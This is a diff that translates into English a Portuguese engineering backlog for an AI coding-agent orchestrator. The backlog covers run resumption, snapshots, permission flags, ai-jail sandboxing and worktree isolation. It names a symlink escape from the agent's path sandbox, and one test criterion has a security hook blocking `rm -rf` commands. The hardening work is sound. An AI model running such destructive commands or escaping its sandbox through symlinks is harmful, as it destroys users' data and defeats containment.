+- **Effort** P · **Risk** low · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q23.1 | O prompt do reviewer contém o diff calculado | `test/orchestrator/design.test.ts` "Q23.1" inspecionando `messages[1]` |
-| Q23.2 | Na sala 05 real, o reviewer emite veredito em ≤ 12 iterações | `hx run --ui` + evento `review` no `events.jsonl` |
+| Q23.1 | The reviewer's prompt contains the computed diff | `test/orchestrator/design.test.ts` "Q23.1" inspecting `messages[1]` |
+| Q23.2 | In the real room 05, the reviewer emits a verdict in ≤ 12 iterations | `hx run --ui` + `review` event in `events.jsonl` |
 
-### Onda 4 — P1 durável e P2 condicionados a dado
+### Wave 4 — durable P1 and P2 conditioned on data
 
-#### Q24 · Retomada por fase com handoff
-- **Origem:** RC-P1-8; H17 (A6). **Problema:** `state.json` é escrito (`runner.ts:91`, `machine.ts:810,896`) e nunca lido; runs `20260917T013626` (747k) e `20261002T005239` (337k) morreram por timeout/503.
-- **Proposta:** `hx resume <runId>` reabre no início da fase gravada, com handoff (Q22) no `extraContext`; tool call sem resultado registrado não é reexecutada; spend somado; não depende de payload no log (D4).
-- **Arquivos:** `src/orchestrator/machine.ts`, `src/workflows/runner.ts`, `src/cli.ts`.
-- **Esforço** M · **Risco** efeito duplicado → retomada na fronteira de fase · **P1**
+#### Q24 · Per-phase resumption with handoff
+- **Origin:** RC-P1-8; H17 (A6). **Problem:** `state.json` is written (`runner.ts:91`, `machine.ts:810,896`) and never read; runs `20260917T013626` (747k) and `20261002T005239` (337k) died from timeout/503.
+- **Proposal:** `hx resume <runId>` reopens at the start of the recorded phase, with a handoff (Q22) in `extraContext`; a tool call without a recorded result is not re-executed; spend added up; it does not depend on payload in the log (D4).
+- **Files:** `src/orchestrator/machine.ts`, `src/workflows/runner.ts`, `src/cli.ts`.
+- **Effort** M · **Risk** duplicated effect → resumption at the phase boundary · **P1**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q24.1 | Run interrompido em IMPLEMENT retoma em IMPLEMENT com handoff | `test/workflows/runner.test.ts` "Q24.1" (LLMError na iteração 3, depois resume) |
-| Q24.2 | Run concluído recusa resume | mesmo arquivo "Q24.2" |
-| Q24.3 | `report.json` retomado aponta `resumedFrom` e soma o spend | mesmo arquivo "Q24.3" |
+| Q24.1 | A run interrupted in IMPLEMENT resumes in IMPLEMENT with a handoff | `test/workflows/runner.test.ts` "Q24.1" (LLMError at iteration 3, then resume) |
+| Q24.2 | A completed run refuses resume | same file "Q24.2" |
+| Q24.3 | The resumed `report.json` points to `resumedFrom` and adds up the spend | same file "Q24.3" |
 
-#### Q25 · Snapshot git sombra e revert
-- **Origem:** H18. **Problema:** não há undo de um run (Júri §3, "Snapshot e undo: N").
-- **Proposta:** antes da primeira mutação, snapshot com `--git-dir` separado; `hx run --revert <id>` restaura só os caminhos que o run mutou.
-- **Arquivos:** `src/kernel/snapshot.ts` (novo), `src/orchestrator/machine.ts`, `src/cli.ts`.
-- **Esforço** M · **Risco** apagar trabalho do usuário → só caminhos mutados · **P2**
+#### Q25 · Shadow git snapshot and revert
+- **Origin:** H18. **Problem:** there is no undo for a run (Júri §3, "Snapshot e undo: N").
+- **Proposal:** before the first mutation, a snapshot with a separate `--git-dir`; `hx run --revert <id>` restores only the paths the run mutated.
+- **Files:** `src/kernel/snapshot.ts` (new), `src/orchestrator/machine.ts`, `src/cli.ts`.
+- **Effort** M · **Risk** deleting the user's work → only mutated paths · **P2**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q25.1 | Snapshot não altera índice, refs nem `git stash list` do usuário | `test/kernel/snapshot.test.ts` "Q25.1" |
-| Q25.2 | `--revert` restaura a árvore (diff vazio) | mesmo arquivo "Q25.2" |
+| Q25.1 | The snapshot does not change the user's index, refs or `git stash list` | `test/kernel/snapshot.test.ts` "Q25.1" |
+| Q25.2 | `--revert` restores the tree (empty diff) | same file "Q25.2" |
 
-#### Q26 · Arquivo desatualizado e edição tolerante condicionada
-- **Origem:** H16. **Problema:** `edit_file` só aceita trecho exato (`fs.ts:114-128`); 0 falhas em 8 chamadas; não há checagem de leitura antiga.
-- **Proposta:** editar arquivo modificado após o último `read_file` falha com "releia"; cascata exato → line-trimmed → whitespace → indentação **só** se Q11.6 medir ≥ 5% de `edit_file` com ERRO; casamento ambíguo recusado listando ocorrências.
-- **Arquivos:** `src/tools/fs.ts`.
-- **Esforço** P (checagem) / M (cascata) · **Risco** edição no lugar errado → sem BlockAnchor/Levenshtein · **P2** · **Fechado com dado (Q62):** a cascata de casamento sai; ERRO de `edit_file` 1,47% (10 de 681) contra o limiar de 5%. A checagem de arquivo desatualizado e a recusa de casamento ambíguo (Q26.1, Q26.3) seguem em `src/tools/fs.ts`
+#### Q26 · Stale file and conditioned tolerant editing
+- **Origin:** H16. **Problem:** `edit_file` only accepts an exact snippet (`fs.ts:114-128`); 0 failures in 8 calls; there is no check for a stale read.
+- **Proposal:** editing a file modified after the last `read_file` fails with "releia"; cascade exact → line-trimmed → whitespace → indentation **only** if Q11.6 measures ≥ 5% of `edit_file` with ERRO; an ambiguous match is refused, listing the occurrences.
+- **Files:** `src/tools/fs.ts`.
+- **Effort** P (check) / M (cascade) · **Risk** edit in the wrong place → no BlockAnchor/Levenshtein · **P2** · **Closed with data (Q62):** the matching cascade is dropped; `edit_file` ERRO at 1.47% (10 of 681) against the 5% threshold. The stale-file check and the refusal of an ambiguous match (Q26.1, Q26.3) stay in `src/tools/fs.ts`
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q26.1 | Edição após modificação externa pós-leitura falha com "releia o arquivo" | `test/tools/fs.test.ts` "Q26.1" |
-| Q26.2 | A cascata só entra com relatório da Q11 mostrando ≥ 5% de ERRO anexado ao PR | inspeção do PR |
-| Q26.3 | Casamento ambíguo é recusado listando as ocorrências | `fs.test.ts` "Q26.3" |
+| Q26.1 | An edit after an external modification following the read fails with "releia o arquivo" | `test/tools/fs.test.ts` "Q26.1" |
+| Q26.2 | The cascade only goes in with a Q11 report showing ≥ 5% ERRO attached to the PR | inspection of the PR |
+| Q26.3 | An ambiguous match is refused, listing the occurrences | `fs.test.ts` "Q26.3" |
 
-#### Q27 · Contenção de caminho resolve symlink
-- **Origem:** RC-P2-15. **Problema:** `Sandbox.resolve` (`fs.ts:65-82`) compara só strings; symlink no repo apontando para fora é lido e escrito.
-- **Proposta:** `realpath` do ancestral existente antes de comparar, no `LocalOperations`.
-- **Arquivos:** `src/tools/fs.ts`.
-- **Esforço** P · **Risco** baixo · **P2**
+#### Q27 · Path containment resolves symlinks
+- **Origin:** RC-P2-15. **Problem:** `Sandbox.resolve` (`fs.ts:65-82`) only compares strings; a symlink in the repo pointing outside is read and written.
+- **Proposal:** `realpath` of the existing ancestor before comparing, in `LocalOperations`.
+- **Files:** `src/tools/fs.ts`.
+- **Effort** P · **Risk** low · **P2**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q27.1 | `write_file` via symlink para `/tmp` dá erro | `test/tools/fs.test.ts` "Q27.1" |
-| Q27.2 | `read_file` via symlink para fora dá erro | `fs.test.ts` "Q27.2" |
+| Q27.1 | `write_file` through a symlink to `/tmp` gives an error | `test/tools/fs.test.ts` "Q27.1" |
+| Q27.2 | `read_file` through a symlink to the outside gives an error | `fs.test.ts` "Q27.2" |
 
-#### Q28 · `yolo` explícito e ferramenta sem `mutates`
-- **Origem:** H20 c3–c4. **Problema:** `yolo` libera tudo sem rastro (`shell.ts:28`); ferramenta sem `mutates` conta como leitura e não é tratada como perigosa.
-- **Proposta:** `yolo` em `hx run` exige `--unsafe-yolo` e grava aviso no report; `ToolRegistry.register` trata `mutates` ausente como `true` para fins de permissão (o efeito de exploração segue Q03).
-- **Arquivos:** W4-T2: `src/tools/shell.ts`, `src/tools/registry.ts`. W4-T3: `src/cli.ts` (flag).
-- **Esforço** P · **Risco** quebrar perfis que dependem de `yolo` · **P2** (sobe para P1 se Q11.6 mostrar BLOQUEADO frequente)
+#### Q28 · Explicit `yolo` and a tool without `mutates`
+- **Origin:** H20 c3–c4. **Problem:** `yolo` allows everything without a trace (`shell.ts:28`); a tool without `mutates` counts as a read and is not treated as dangerous.
+- **Proposal:** `yolo` in `hx run` requires `--unsafe-yolo` and records a warning in the report; `ToolRegistry.register` treats a missing `mutates` as `true` for permission purposes (the exploration effect follows Q03).
+- **Files:** W4-T2: `src/tools/shell.ts`, `src/tools/registry.ts`. W4-T3: `src/cli.ts` (flag).
+- **Effort** P · **Risk** breaking profiles that depend on `yolo` · **P2** (rises to P1 if Q11.6 shows frequent BLOQUEADO)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q28.1 | `yolo` sem `--unsafe-yolo` é recusado; com a flag, o report tem `warnings: ["yolo"]` | `test/cli.test.ts` "Q28.1" |
-| Q28.2 | Tool sem `mutates` declarado é tratada como mutante para permissão | `test/tools/registry.test.ts` "Q28.2" |
+| Q28.1 | `yolo` without `--unsafe-yolo` is refused; with the flag, the report has `warnings: ["yolo"]` | `test/cli.test.ts` "Q28.1" |
+| Q28.2 | A tool without a declared `mutates` is treated as mutating for permission | `test/tools/registry.test.ts` "Q28.2" |
 
-#### Q29 · Spill de saída grande (condicionado)
-- **Origem:** H15. **Problema:** teto de 200k chars (`loop.ts:59-64`), mas o maior incremento observado foi ~8,7k tokens.
-- **Proposta:** resultado > 16k chars vai para `.ai/runs/<id>/spill/<n>.txt` com cabeça, cauda e caminho; leitura do spill não conta para exploração (ou decisão contrária registrada). Só entra se Q11 mostrar ganho.
-- **Arquivos:** `src/kernel/loop.ts`, `src/tools/fs.ts`.
-- **Esforço** P · **Risco** modelo não ler o que importa · **P2** · **Fechado com dado (Q62):** 17 de 275 turnos de uma ferramenta passam de 16k caracteres (14 são `read_file`, que já corta em 40k); o excesso arrastado no histórico é ~3,1% dos 45,4M tokens de entrada, ~90% em cache
+#### Q29 · Spill of large output (conditioned)
+- **Origin:** H15. **Problem:** 200k-char ceiling (`loop.ts:59-64`), but the largest increment observed was ~8.7k tokens.
+- **Proposal:** a result > 16k chars goes to `.ai/runs/<id>/spill/<n>.txt` with head, tail and path; reading the spill does not count toward exploration (or a contrary decision recorded). It only goes in if Q11 shows a gain.
+- **Files:** `src/kernel/loop.ts`, `src/tools/fs.ts`.
+- **Effort** P · **Risk** the model not reading what matters · **P2** · **Closed with data (Q62):** 17 of 275 single-tool turns exceed 16k characters (14 are `read_file`, which already cuts at 40k); the excess dragged along in the history is ~3.1% of the 45.4M input tokens, ~90% cached
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q29.1 | Saída de 100k gera spill e o modelo recebe cabeça+cauda+caminho | `loop.test.ts` "Q29.1" |
-| Q29.2 | `read_file` com offset lê o spill sem contar como exploração | `loop.test.ts` "Q29.2" |
-| Q29.3 | Merge só com A×B mostrando queda de tokens sem regressão | relatório da Q11 no PR |
+| Q29.1 | A 100k output produces a spill and the model receives head+tail+path | `loop.test.ts` "Q29.1" |
+| Q29.2 | `read_file` with an offset reads the spill without counting as exploration | `loop.test.ts` "Q29.2" |
+| Q29.3 | Merge only with an A×B showing a drop in tokens without regression | Q11 report in the PR |
 
-#### Q30 · Worktree para filhos de `spawn_team`
-- **Origem:** H19. **Problema:** ADR-0014 é só processo; `team.ts` roda filhos no mesmo root.
-- **Proposta:** `isolation: worktree` → `git worktree add` por filho, devolve `git diff` como patch; pai aplica em sequência e reporta conflitos; remoção garantida no abort; `node_modules` por symlink.
-- **Arquivos:** `src/tools/team.ts`, `src/operations/worktree.ts` (novo).
-- **Esforço** M · **Risco** `bun-types` ausente no worktree (visto em `.claude/worktrees/simulados`) · **P2**
+#### Q30 · Worktree for `spawn_team` children
+- **Origin:** H19. **Problem:** ADR-0014 is only process; `team.ts` runs children in the same root.
+- **Proposal:** `isolation: worktree` → `git worktree add` per child, returns `git diff` as a patch; the parent applies them in sequence and reports conflicts; removal guaranteed on abort; `node_modules` via symlink.
+- **Files:** `src/tools/team.ts`, `src/operations/worktree.ts` (new).
+- **Effort** M · **Risk** `bun-types` missing in the worktree (seen in `.claude/worktrees/simulados`) · **P2**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q30.1 | Cada filho recebe worktree próprio e devolve patch | `test/tools/team.test.ts` "Q30.1" em repo temporário |
-| Q30.2 | Dois filhos no mesmo arquivo: conflito reportado sem corromper o principal | mesmo arquivo "Q30.2" |
-| Q30.3 | `git worktree list` limpo após sucesso e abort | mesmo arquivo "Q30.3" |
+| Q30.1 | Each child receives its own worktree and returns a patch | `test/tools/team.test.ts` "Q30.1" in a temporary repo |
+| Q30.2 | Two children on the same file: conflict reported without corrupting the main one | same file "Q30.2" |
+| Q30.3 | `git worktree list` clean after success and abort | same file "Q30.3" |
 
-#### Q31 · Backend padrão do `hx run` (decisão do operador)
-- **Origem:** H23; RC-P2-18. **Problema:** padrão `local` (`config.ts:367`); jail só para workers (`jail.ts:40`).
-- **Proposta:** D7 — já: report registra o backend e emite `unsandboxed_run` em `local`. **Se o operador escolher jail:** `hx init` grava `backend = "jail"` quando `ai-jail` existe e cai para `local` com aviso quando não.
-- **Decisão (2026-10-03):** jail como padrão, com falha fechada (D7). `[operations].backend` ausente vale `jail`; sem `ai-jail` no PATH o `buildOperations` lança erro acionável (instalar ou declarar `backend = "local"`), nunca cai em `local` em silêncio. O git de worktree passou a funcionar dentro do jail (A12b).
-- **Arquivos:** `src/config/index.ts`, `src/cli-commands/init.ts`, `src/operations/factory.ts`, `src/operations/jail.ts`.
-- **Esforço** P · **Risco** portões que precisam de rede (`bun install`): ver §12.2 · **P2** · **Implementado** (`3944a88`, `af6d887`, merge `e328ec1`; `68c7b5d` no doctor)
+#### Q31 · Default backend of `hx run` (operator's decision)
+- **Origin:** H23; RC-P2-18. **Problem:** default `local` (`config.ts:367`); jail only for workers (`jail.ts:40`).
+- **Proposal:** D7 — now: the report records the backend and emits `unsandboxed_run` on `local`. **If the operator chooses jail:** `hx init` writes `backend = "jail"` when `ai-jail` exists and falls back to `local` with a warning when it does not.
+- **Decision (2026-10-03):** jail as the default, failing closed (D7). A missing `[operations].backend` means `jail`; without `ai-jail` on the PATH `buildOperations` throws an actionable error (install it or declare `backend = "local"`), it never falls back to `local` silently. Worktree git now works inside the jail (A12b).
+- **Files:** `src/config/index.ts`, `src/cli-commands/init.ts`, `src/operations/factory.ts`, `src/operations/jail.ts`.
+- **Effort** P · **Risk** gates that need network (`bun install`): see §12.2 · **P2** · **Implemented** (`3944a88`, `af6d887`, merge `e328ec1`; `68c7b5d` in the doctor)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q31.1 | Report registra o backend; `local` emite `unsandboxed_run` | `test/orchestrator/unsandboxed-warning.test.ts` "Q31.1" |
-| Q31.2 | `hx init` com `ai-jail` no PATH gera `backend = "jail"`; sem ele, `local` com aviso | `test/cli-commands/init.test.ts` "Q31.2" |
-| Q31.3 | `[operations].backend` ausente vale `jail`, marcado como não declarado | `test/config.test.ts` "Q31.3" |
-| Q31.4 | Backend `jail` sem `ai-jail` falha fechado com mensagem acionável; `local` declarado nunca consulta o ai-jail | `test/operations/factory.test.ts` "Q31.4" |
-| Q31.6–Q31.9 | Plano de montagem do git por entrada; ai-jail real: orquestrador faz status/add/commit/diff num worktree, worker só status/diff | `test/operations/jail-git.test.ts` "Q31.6"–"Q31.9" |
-| Q31.10–Q31.11 | `.ai-jail` não é gravado (`--no-save-config`), é ignorado no `.gitignore` do `hx init` e não conta como mudança do agente | `test/cli-commands/init.test.ts` "Q31.10"; `test/operations/jail-git.test.ts` e `test/workflows/wiki-git.test.ts` "Q31.11" |
+| Q31.1 | The report records the backend; `local` emits `unsandboxed_run` | `test/orchestrator/unsandboxed-warning.test.ts` "Q31.1" |
+| Q31.2 | `hx init` with `ai-jail` on the PATH generates `backend = "jail"`; without it, `local` with a warning | `test/cli-commands/init.test.ts` "Q31.2" |
+| Q31.3 | A missing `[operations].backend` means `jail`, marked as undeclared | `test/config.test.ts` "Q31.3" |
+| Q31.4 | Backend `jail` without `ai-jail` fails closed with an actionable message; a declared `local` never consults ai-jail | `test/operations/factory.test.ts` "Q31.4" |
+| Q31.6–Q31.9 | Per-entry git mounting plan; real ai-jail: the orchestrator does status/add/commit/diff in a worktree, the worker only status/diff | `test/operations/jail-git.test.ts` "Q31.6"–"Q31.9" |
+| Q31.10–Q31.11 | `.ai-jail` is not written (`--no-save-config`), is ignored in `hx init`'s `.gitignore` and does not count as an agent change | `test/cli-commands/init.test.ts` "Q31.10"; `test/operations/jail-git.test.ts` and `test/workflows/wiki-git.test.ts` "Q31.11" |
 
-#### Q32 · Hooks do projeto sob o `check` e dependência T1
-- **Origem:** RC-P2-14; H30 (A5). **Problema:** `.ai/hooks/security_monitor.ts:5,14` vigia `bash`, que não existe (a tool é `run_command`), e usa `any` (`:7`); `biome check src test` (`package.json:10`) não cobre `.ai/`; `minimatch` (`package.json:35`) é dependência de runtime usada só por `.ai/hooks/protected_paths.ts:2`.
-- **Proposta:** reescrever `security_monitor` sobre `run_command` com teste (ou remover); incluir `.ai/hooks` no `check`; trocar `minimatch` por `Bun.Glob` em `protected_paths.ts` e remover a dependência, ou registrar a exceção no CLAUDE.md T1.
-- **Arquivos:** `.ai/hooks/*.ts`, `package.json`, `biome.json`, `test/hooks/`.
-- **Esforço** P · **Risco** semântica de glob → testes de `protected_paths` · **P2**
+#### Q32 · Project hooks under `check` and the T1 dependency
+- **Origin:** RC-P2-14; H30 (A5). **Problem:** `.ai/hooks/security_monitor.ts:5,14` watches `bash`, which does not exist (the tool is `run_command`), and uses `any` (`:7`); `biome check src test` (`package.json:10`) does not cover `.ai/`; `minimatch` (`package.json:35`) is a runtime dependency used only by `.ai/hooks/protected_paths.ts:2`.
+- **Proposal:** rewrite `security_monitor` over `run_command` with a test (or remove it); include `.ai/hooks` in `check`; replace `minimatch` with `Bun.Glob` in `protected_paths.ts` and remove the dependency, or record the exception in CLAUDE.md T1.
+- **Files:** `.ai/hooks/*.ts`, `package.json`, `biome.json`, `test/hooks/`.
+- **Effort** P · **Risk** glob semantics → `protected_paths` tests · **P2**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q32.1 | `bun run check` cobre `.ai/hooks` | inspeção de `package.json` |
-| Q32.2 | O hook bloqueia `run_command` com `rm -rf` (se mantido) | `test/hooks/security-monitor.test.ts` "Q32.2" |
-| Q32.3 | `package.json` sem `minimatch`, ou CLAUDE.md T1 cita a exceção | `bun run check`; diff |
+| Q32.1 | `bun run check` covers `.ai/hooks` | inspection of `package.json` |
+| Q32.2 | The hook blocks `run_command` with `rm -rf` (if kept) | `test/hooks/security-monitor.test.ts` "Q32.2" |
+| Q32.3 | `package.json` without `minimatch`, or CLAUDE.md T1 cites the exception | `bun run check`; diff |
 
-#### Q33 · Leituras paralelas (condicionado)
-- **Origem:** RC-P2-17. **Problema:** `runToolCalls` é um `for` sequencial (`loop.ts:435`); pesa só latência.
-- **Proposta:** `Promise.all` para chamadas consecutivas de efeito `read` declarado, mantendo a ordem dos `role:"tool"`. Só com medição da Q11 (wall_s).
-- **Arquivos:** `src/kernel/loop.ts`.
-- **Esforço** P · **Risco** hooks com estado · **P2** · **Fechado com dado (Q62):** 388 sequências de ≥ 2 leituras no mesmo turno; paralelizar economizaria 138 s de 20.645 s (0,67% do `wall_s`)
+#### Q33 · Parallel reads (conditioned)
+- **Origin:** RC-P2-17. **Problem:** `runToolCalls` is a sequential `for` (`loop.ts:435`); it only weighs on latency.
+- **Proposal:** `Promise.all` for consecutive calls with a declared `read` effect, keeping the order of the `role:"tool"` messages. Only with Q11's measurement (wall_s).
+- **Files:** `src/kernel/loop.ts`.
+- **Effort** P · **Risk** stateful hooks · **P2** · **Closed with data (Q62):** 388 sequences of ≥ 2 reads in the same turn; parallelizing would save 138 s out of 20,645 s (0.67% of `wall_s`)
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q33.1 | 3 leituras de 100 ms terminam em < 200 ms | `loop.test.ts` "Q33.1" |
-| Q33.2 | Ordem dos resultados = ordem dos `tool_calls` | mesmo teste |
+| Q33.1 | 3 reads of 100 ms finish in < 200 ms | `loop.test.ts` "Q33.1" |
+| Q33.2 | Order of the results = order of the `tool_calls` | same test |
 
-### Onda 5 — backlog P3
+### Wave 5 — P3 backlog
 
-| Item | Origem | Problema (evidência) | Critério | Como se verifica | Arquivos | Esf. |
+| Item | Origin | Problem (evidence) | Criterion | How to verify | Files | Eff. |
 |---|---|---|---|---|---|---|
-| **Q34** Saída estruturada de subagente | H24 | `delegate` devolve texto livre (`subagent.ts`); 0 usos nos runs | Q34.1: perfil com `output_schema` termina com `complete_task` validado; erro de schema → ≤ 1 nudge | `test/tools/subagent.test.ts` "Q34.1" | `src/tools/subagent.ts`, `src/tools/team.ts`, `src/subagents/profiles.ts` | M |
-| **Q35** Compactação que preserva o essencial | H25 | `microcompact` elide qualquer `role:"tool"` do meio, inclusive `skill_open` (`compaction.ts:94-110`); nunca disparou | Q35.1: `skill_open` nunca elidido; Q35.2: resumo traz "Arquivos tocados"; Q35.3: transcript pré-resumo em `history-<n>.jsonl` redigido | `test/kernel/compaction.test.ts` "Q35.1–3" | `src/kernel/compaction.ts` | M · **Implementado** (`abe586a`; guarda `955d108`; A81) |
-| **Q36** Fase PLAN por capacidade (condicionada) | H26 (A11) | `implement.ts:23-119` não tem PLAN | Q36.1: `plan: true` roda PLAN com `writePaths=[.ai/runs/<id>/plan.md]`; escrita fora negada; Q36.2: tier próprio | `test/workflows/runner.test.ts` "Q36.1–2" | `src/workflows/implement.ts`, `src/orchestrator/machine.ts` | M · **Implementado** (`6e17240`; A82) |
-| **Q37** AGENTS.md hierárquico com teto e aviso | H27 | só `AGENTS.md` (até 2026-10-06 em .ai/) (`config.ts:364`, `machine.ts:308-313`) | Q37.1: AGENTS.md da raiz ao cwd concatenados; > 32 KiB emite `instructions_truncated` | `test/orchestrator/project-context.test.ts` "Q37.1" | `src/config/index.ts`, `src/orchestrator/machine.ts` | P |
-| **Q38** Rede por allowlist de domínio no jail | H28 | `network[]` lança erro (`workers/runner.ts:63-67`) | Q38.1: `network: ["registry.npmjs.org"]` libera só esse host; Q38.2: negação emite `network_denied` | `test/operations/jail.test.ts` "Q38.1–2" (integração) | `src/operations/jail.ts`, `src/workers/runner.ts` | G |
-| **Q39** Keep Rate dos commits | H29 | sem métrica de permanência de código | Q39.1: `hx stats --keep-rate --since 30d` calcula via `git blame` as linhas da tool `commit` ainda no HEAD | `test/cli-commands/stats.test.ts` "Q39.1" | `src/cli-commands/stats.ts` | M |
+| **Q34** Structured subagent output | H24 | `delegate` returns free text (`subagent.ts`); 0 uses in the runs | Q34.1: a profile with `output_schema` ends with a validated `complete_task`; schema error → ≤ 1 nudge | `test/tools/subagent.test.ts` "Q34.1" | `src/tools/subagent.ts`, `src/tools/team.ts`, `src/subagents/profiles.ts` | M |
+| **Q35** Compaction that preserves the essentials | H25 | `microcompact` elides any `role:"tool"` in the middle, including `skill_open` (`compaction.ts:94-110`); it never fired | Q35.1: `skill_open` never elided; Q35.2: the summary carries "Arquivos tocados"; Q35.3: pre-summary transcript in a redacted `history-<n>.jsonl` | `test/kernel/compaction.test.ts` "Q35.1–3" | `src/kernel/compaction.ts` | M · **Implemented** (`abe586a`; guard `955d108`; A81) |
+| **Q36** PLAN phase by capability (conditioned) | H26 (A11) | `implement.ts:23-119` has no PLAN | Q36.1: `plan: true` runs PLAN with `writePaths=[.ai/runs/<id>/plan.md]`; writes outside denied; Q36.2: its own tier | `test/workflows/runner.test.ts` "Q36.1–2" | `src/workflows/implement.ts`, `src/orchestrator/machine.ts` | M · **Implemented** (`6e17240`; A82) |
+| **Q37** Hierarchical AGENTS.md with a ceiling and warning | H27 | only `AGENTS.md` (until 2026-10-06 in .ai/) (`config.ts:364`, `machine.ts:308-313`) | Q37.1: AGENTS.md from the root to the cwd concatenated; > 32 KiB emits `instructions_truncated` | `test/orchestrator/project-context.test.ts` "Q37.1" | `src/config/index.ts`, `src/orchestrator/machine.ts` | P |
+| **Q38** Network by domain allowlist in the jail | H28 | `network[]` throws an error (`workers/runner.ts:63-67`) | Q38.1: `network: ["registry.npmjs.org"]` allows only that host; Q38.2: a denial emits `network_denied` | `test/operations/jail.test.ts` "Q38.1–2" (integration) | `src/operations/jail.ts`, `src/workers/runner.ts` | G |
+| **Q39** Keep Rate of commits | H29 | no code permanence metric | Q39.1: `hx stats --keep-rate --since 30d` computes via `git blame` the lines from the `commit` tool still at HEAD | `test/cli-commands/stats.test.ts` "Q39.1" | `src/cli-commands/stats.ts` | M |
 
-### Onda 6 — coexistência wiki × ai-memory × compactação × cache × ai-jail
+### Wave 6 — coexistence of wiki × ai-memory × compaction × cache × ai-jail
 
-Itens vindos da sessão da wiki (ADR-0019/0020), validados no código em 2026-10-03 sobre
-`main` @ `885d11a`. A fronteira entre as camadas está no ADR-0021. Q40, Q42, Q43 e Q47 foram
-mesclados no `main` em `a56a373`; Q43.5 em `7fb49bf`; Q44 em `c0e6335`/`79cd937` e, com o jail
-por caminho (A18), em `1ee4127`. Q45 vive nos critérios de Q24. Q41 e Q46 seguem condicionados
+Items coming from the wiki session (ADR-0019/0020), validated in the code on 2026-10-03 against
+`main` @ `885d11a`. The boundary between the layers is in ADR-0021. Q40, Q42, Q43 and Q47 were
+merged into `main` in `a56a373`; Q43.5 in `7fb49bf`; Q44 in `c0e6335`/`79cd937` and, with the
+per-path jail (A18), in `1ee4127`. Q45 lives in Q24's criteria. Q41 and Q46 remain conditioned
 (G3, G5).
 
-#### Q40 · Falha fechada no `changedFiles` (git indisponível)
-- **Origem:** sessão da wiki. **Problema:** `changedFiles` devolvia `[]` quando `git status --porcelain -uall` falhava (`main` @ `885d11a`, `src/workflows/wiki.ts:19`): no workflow `spec` o portão `escopo-docs` passava sem ver nada (`spec.ts:102`), e no `implement` o impacto na wiki ficava vazio como se nada tivesse mudado. Caso real (A12): worktree sob ai-jail sem o repositório principal montado.
-- **Proposta:** `changedFiles` devolve `null` e emite `wiki_git_unavailable` uma vez por run; `scopeGate` reprova o `escopo-docs` sem git; `withWikiGate` grava o impacto como "desconhecido" (`state.data.wikiImpactUnknown`) e o revisor recebe essa nota. O `implement.ts` não muda: a nota chega pelo `wikiReviewNote`.
-- **Arquivos:** `src/workflows/wiki.ts`, `src/workflows/spec.ts`; teste `test/workflows/wiki-git.test.ts`.
-- **Esforço** P · **Risco** baixo (o workflow `spec` passa a reprovar onde antes mentia) · **P1** · **Implementado**
+#### Q40 · Fail closed in `changedFiles` (git unavailable)
+- **Origin:** wiki session. **Problem:** `changedFiles` returned `[]` when `git status --porcelain -uall` failed (`main` @ `885d11a`, `src/workflows/wiki.ts:19`): in the `spec` workflow the `escopo-docs` gate passed without seeing anything (`spec.ts:102`), and in `implement` the wiki impact was empty as if nothing had changed. Real case (A12): a worktree under ai-jail without the main repository mounted.
+- **Proposal:** `changedFiles` returns `null` and emits `wiki_git_unavailable` once per run; `scopeGate` fails `escopo-docs` without git; `withWikiGate` records the impact as "unknown" (`state.data.wikiImpactUnknown`) and the reviewer receives that note. `implement.ts` does not change: the note arrives through `wikiReviewNote`.
+- **Files:** `src/workflows/wiki.ts`, `src/workflows/spec.ts`; test `test/workflows/wiki-git.test.ts`.
+- **Effort** P · **Risk** low (the `spec` workflow now fails where it used to lie) · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q40.1 | Git falhando: `changedFiles` devolve `null` e `wiki_git_unavailable` aparece 1× por run | `test/workflows/wiki-git.test.ts` "Q40.1" |
-| Q40.2 | Workflow `spec`: sem git no início ou no fim, `escopo-docs` reprova com mensagem "git indisponível" | mesmo arquivo "Q40.2" |
-| Q40.3 | Workflow `implement`: sem git, impacto "desconhecido" no `wikiReviewNote` | mesmo arquivo "Q40.3" |
-| Q40.4 | ai-jail real: o worktree responde ao git nos dois modos (orquestrador e worker), com o `.git` comum montado por entrada (A12b); repo comum segue respondendo. *Mudou de sentido em `af6d887`: antes provava a falha fechada, que Q40.1–Q40.3 continuam cobrindo quando o git de fato falta* | mesmo arquivo "Q40.4" (pulado se não houver `ai-jail`) |
+| Q40.1 | Git failing: `changedFiles` returns `null` and `wiki_git_unavailable` appears 1× per run | `test/workflows/wiki-git.test.ts` "Q40.1" |
+| Q40.2 | `spec` workflow: without git at the start or at the end, `escopo-docs` fails with the message "git indisponível" | same file "Q40.2" |
+| Q40.3 | `implement` workflow: without git, "unknown" impact in `wikiReviewNote` | same file "Q40.3" |
+| Q40.4 | Real ai-jail: the worktree responds to git in both modes (orchestrator and worker), with the common `.git` mounted per entry (A12b); a common repo keeps responding. *Changed meaning in `af6d887`: before it proved the fail-closed, which Q40.1–Q40.3 keep covering when git is actually missing* | same file "Q40.4" (skipped if there is no `ai-jail`) |
 
-#### Q41 · Ordem estável → volátil do contexto (condicionado a Q12)
-- **Origem:** sessão da wiki; depende de Q12. **Problema:** `contextBlock()` empurra o bloco `<wiki>` (que varia com a tarefa e com o catálogo) antes de `<skills_disponiveis>` e `<portoes_de_validacao>` (`src/orchestrator/machine.ts:377,386-390`); tudo vira o prefixo de messages[1] (`src/kernel/loop.ts:178`). Uma página nova na wiki invalida o cache da parte estável que vem depois. O proxy repassa `cached_tokens` (A13), então o efeito é mensurável.
